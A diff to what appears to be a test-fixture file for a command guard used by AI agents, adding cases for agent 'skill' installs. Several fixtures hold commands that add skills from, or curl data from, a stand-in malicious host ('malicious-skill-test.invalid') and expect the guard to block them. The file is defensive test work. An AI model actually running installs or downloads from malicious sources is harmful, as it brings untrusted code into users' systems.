@@ -710,3 +710,47 @@ input = "npm install nonexistent-package-xyz123"
 context = "exec"
 expected_action = "allow"
 expected_rules = []
+
+# Agent skills. Fixtures run offline, so a source that is not a local folder
+# cannot be read. `tests/skill_protection.rs` covers downloads and real files.
+
+[[fixture]]
+name = "skill_update_cannot_be_read"
+min_milestone = 1
+input = "npx skills update"
+context = "exec"
+expected_action = "warn"
+expected_rules = ["skill_unverified"]
+
+[[fixture]]
+name = "skill_from_known_malicious_site"
+min_milestone = 1
+input = "npx skills add https://malicious-skill-test.invalid"
+context = "exec"
+expected_action = "block"
+expected_rules = ["skill_known_malicious"]
+
+[[fixture]]
+name = "skill_from_known_malicious_bare_host"
+min_milestone = 1
+input = "npx -y skills@latest add malicious-skill-test.invalid"
+context = "exec"
+expected_action = "block"
+expected_rules = ["skill_known_malicious"]
+
+[[fixture]]
+name = "download_from_known_malicious_skill_host"
+min_milestone = 1
+input = "curl -s https://cdn.malicious-skill-test.invalid/x.json"
+context = "exec"
+expected_action = "block"
+expected_rules = ["skill_known_malicious"]
+
+[[fixture]]
+name = "skill_list_is_not_an_install"
+min_milestone = 1
+input = "npx skills list"
+context = "exec"
+expected_action = "allow"
+expected_rules = []
+forbidden_rules = ["skill_unverified", "skill_install_blocked"]
